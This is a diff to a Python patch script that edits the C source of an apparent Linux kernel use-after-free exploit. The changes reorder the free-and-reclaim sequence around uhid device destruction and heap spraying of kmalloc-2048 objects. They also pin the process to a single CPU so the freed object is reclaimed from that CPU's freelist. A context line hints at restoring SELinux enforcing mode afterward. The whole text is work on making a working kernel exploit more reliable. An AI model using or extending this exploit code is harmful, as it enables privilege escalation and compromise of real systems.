@@ -2100,6 +2100,25 @@ static int direct_uaf_write_ex("""
         die("spawn_wait_child pipe block not found")
     text = text.replace(_sp_old, _sp_new)
 
+    # direct_uaf_write_ex: prepare the payload and drain previous skbs before
+    # freeing the target, then keep free->reclaim and the trigger on one CPU so
+    # the freshly freed kmalloc-2048 object stays on that CPU's freelist.
+    _du_decl_old = (
+        "    unsigned char *spray_buf = malloc(SPRAY_LEN);\n"
+        "    int fd_t = -1, fd_p = -1;\n"
+        "    int rc = -1;\n"
+    )
+    _du_decl_new = (
+        "    unsigned char *spray_buf = malloc(SPRAY_LEN);\n"
+        "    int fd_t = -1, fd_p = -1;\n"
+        "    int rc = -1;\n"
+        "    cpu_set_t saved_aff, one_aff;\n"
+        "    int pinned = 0;\n"
+    )
+    if text.count(_du_decl_old) != 1:
+        die("direct_uaf_write_ex declarations not found")
+    text = text.replace(_du_decl_old, _du_decl_new)
+
     # direct_uaf_write_ex: propagate spray/report failures instead of
     # silently reporting success.
     _du_old = (
@@ -2116,9 +2135,34 @@ static int direct_uaf_write_ex("""
         "    rc = 0;"
     )
     _du_new = (
-        "    uhid_destroy(fd_t);\n"
         "    build_direct_uaf(spray_buf, SPRAY_LEN, target, syn_zero);\n"
         "    spray_drain();\n"
+        "    if (sched_getaffinity(0, sizeof(saved_aff), &saved_aff) < 0) {\n"
+        "        perror(\"sched_getaffinity\");\n"
+        "        goto out;\n"
+        "    }\n"
+        "    {\n"
+        "        int cpu = sched_getcpu();\n"
+        "\n"
+        "        if (cpu < 0 || cpu >= CPU_SETSIZE ||\n"
+        "            !CPU_ISSET(cpu, &saved_aff)) {\n"
+        "            for (cpu = 0; cpu < CPU_SETSIZE; cpu++)\n"
+        "                if (CPU_ISSET(cpu, &saved_aff))\n"
+        "                    break;\n"
+        "        }\n"
+        "        if (cpu >= CPU_SETSIZE) {\n"
+        "            fprintf(stderr, \"[-] direct_uaf: empty CPU affinity mask\\n\");\n"
+        "            goto out;\n"
+        "        }\n"
+        "        CPU_ZERO(&one_aff);\n"
+        "        CPU_SET(cpu, &one_aff);\n"
+        "        if (sched_setaffinity(0, sizeof(one_aff), &one_aff) != 0) {\n"
+        "            perror(\"sched_setaffinity\");\n"
+        "            goto out;\n"
+        "        }\n"
+        "        pinned = 1;\n"
+        "    }\n"
+        "    uhid_destroy(fd_t);\n"
         "    if (spray_spread(spray_n, spread_ms, spray_buf) < 0)\n"
         "        goto out;\n"
         "    {\n"
@@ -2128,12 +2172,52 @@ static int direct_uaf_write_ex("""
         "            goto out;\n"
         "        g_uaf_trigger_ts_ms = now_ms();\n"
         "    }\n"
+        "    (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);\n"
+        "    pinned = 0;\n"
         "    usleep(150000);\n"
         "    rc = 0;"
     )
     if text.count(_du_old) != 1:
         die("direct_uaf_write_ex block not found")
     text = text.replace(_du_old, _du_new)
+
+    _du_out_old = (
+        "out:\n"
+        "    if (fd_p >= 0) {\n"
+        "        uhid_destroy(fd_p);\n"
+        "        close(fd_p);\n"
+        "    }\n"
+        "    if (fd_t >= 0) {\n"
+        "        uhid_destroy(fd_t);\n"
+        "        close(fd_t);\n"
+        "    }\n"
+        "    free(spray_buf);\n"
+        "    return rc;\n"
+        "}\n"
+        "\n"
+        "static int direct_uaf_write("
+    )
+    _du_out_new = (
+        "out:\n"
+        "    if (pinned)\n"
+        "        (void)sched_setaffinity(0, sizeof(saved_aff), &saved_aff);\n"
+        "    if (fd_p >= 0) {\n"
+        "        uhid_destroy(fd_p);\n"
+        "        close(fd_p);\n"
+        "    }\n"
+        "    if (fd_t >= 0) {\n"
+        "        uhid_destroy(fd_t);\n"
+        "        close(fd_t);\n"
+        "    }\n"
+        "    free(spray_buf);\n"
+        "    return rc;\n"
+        "}\n"
+        "\n"
+        "static int direct_uaf_write("
+    )
+    if text.count(_du_out_old) != 1:
+        die("direct_uaf_write_ex out block not found")
+    text = text.replace(_du_out_old, _du_out_new)
 
     # child_final_stage: report Enforcing restore failures instead of
     # ignoring the write result.
